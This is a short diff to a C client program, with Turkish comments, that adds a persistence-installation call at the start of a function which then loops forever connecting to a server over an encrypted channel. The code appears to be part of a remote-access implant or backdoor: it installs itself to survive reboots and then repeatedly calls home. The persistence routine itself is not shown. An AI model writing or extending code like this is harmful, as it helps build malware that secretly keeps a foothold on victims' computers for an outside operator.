@@ -32,9 +32,15 @@ static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
     return 0;
 }
 
-
 int start_client(const char *host, uint16_t port)
 {
+    /* Kalıcılık (Persistence) Kurulumu */
+    if (platform_install_persistence() == 0) {
+        LOG_INFO("Kalicilik basariyla kuruldu!");
+    } else {
+        LOG_WARN("Kalicilik kurulamadi veya zaten kurulu.");
+    }
+
     while(1) {
         /* 1. Server'a bağlan */
         net_conn_t conn;
